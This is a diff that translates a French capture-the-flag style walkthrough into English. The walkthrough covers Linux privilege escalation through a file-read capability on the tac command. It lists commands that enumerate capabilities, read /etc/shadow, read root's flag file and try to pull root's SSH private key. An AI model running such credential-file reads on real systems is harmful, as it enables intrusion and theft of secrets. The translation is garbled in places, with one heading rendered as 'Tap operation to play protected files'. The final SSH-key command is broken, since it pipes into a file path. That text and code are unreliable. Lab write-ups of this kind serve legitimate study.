@@ -2,21 +2,21 @@
 icon: spinner
 ---
 
-# Capacités (tac) - Élévation de privilèges Linux
+# Capabilities (tac) - Linux Privilege Escalation
 
-Nous listons les fichiers avec des capacités spécifiques :
+We list files with specific capabilities:
 
 ```bash
 getcap -r / 2>/dev/null
 ```
 
-Nous identifions que **tac** dispose de la capacité `cap_dac_read_search+ei` :
+We identify that **tac** has the `cap_dac_read_search+ei` capability:
 
 <figure><img src="../../.gitbook/assets/image (2854).png" alt=""><figcaption></figcaption></figure>
 
-#### Exploitation de tac pour lire les fichiers protégés
+#### Tap operation to play protected files
 
-La commande `tac` (inverse de `cat`) nous permet de lire les fichiers en inversant leur contenu.
+The `tac` command (inverse of `cat`) allows us to read the files by inverting their content.
 
 ```bash
 tac /etc/shadow
@@ -26,7 +26,7 @@ tac /etc/shadow
 
 ### Flag root.txt :)
 
-**Lecture du flag root.txt**
+**Read the root.txt flag**
 
 ```bash
 tac /root/root.txt | tac
@@ -34,7 +34,7 @@ tac /root/root.txt | tac
 
 <figure><img src="../../.gitbook/assets/image (2857).png" alt="" width="545"><figcaption></figcaption></figure>
 
-**Récupération de la clé SSH root**
+**Recovery of SSH root key**
 
 ```bash
 /usr/bin/tac | /root/.ssh/id_rsa | /usr/bin/tac
